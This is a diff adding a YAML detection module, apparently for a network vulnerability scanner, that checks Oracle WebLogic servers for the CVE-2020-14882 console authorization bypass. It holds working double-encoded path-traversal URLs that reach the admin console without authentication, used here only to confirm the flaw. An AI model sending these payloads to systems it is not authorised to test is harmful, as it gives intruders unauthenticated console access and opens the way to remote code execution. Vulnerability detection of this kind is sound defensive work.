@@ -1,0 +1,60 @@
+info:
+  name: weblogic_cve_2020_14882_vuln
+  author: emmanuelmj
+  severity: 9.8
+  description: >
+    CVE-2020-14882 (CVSS 9.8, CISA KEV) is an authorization bypass in the Oracle WebLogic
+    Server Console component. A path-traversal URL reaches the administration console
+    (consolejndi.portal) without authentication; chained with CVE-2020-14883 it becomes
+    unauthenticated remote code execution. Affected versions are 10.3.6.0.0, 12.1.3.0.0,
+    12.2.1.3.0, 12.2.1.4.0 and 14.1.1.0.0. This module is non-destructive - it only confirms
+    the console page is served to an unauthenticated request and does not chain
+    CVE-2020-14883, run commands, or write files.
+  reference:
+    - https://nvd.nist.gov/vuln/detail/CVE-2020-14882
+    - https://www.oracle.com/security-alerts/cpuoct2020.html
+  profiles:
+    - vuln
+    - http
+    - critical_severity
+    - cve
+    - cve2020
+    - cisa_kev
+    - weblogic
+    - auth_bypass
+    - path_traversal
+
+payloads:
+  - library: http
+    steps:
+      - method: get
+        timeout: 3
+        headers:
+          User-Agent: "{user_agent}"
+        allow_redirects: false
+        ssl: false
+        url:
+          nettacker_fuzzer:
+            input_format: "{{schema}}://{target}:{{ports}}/{{paths}}"
+            prefix: ""
+            suffix: ""
+            interceptors:
+            data:
+              paths:
+                - "console/css/%252e%252e%252fconsolejndi.portal"
+                - "console/images/%252e%252e%252fconsolejndi.portal"
+              schema:
+                - "http"
+                - "https"
+              ports:
+                - 7001
+                - 7002
+        response:
+          condition_type: and
+          conditions:
+            status_code:
+              regex: "200"
+              reverse: false
+            content:
+              regex: "WLS Console JNDI Viewer|JNDI Tree Structure"
+              reverse: false
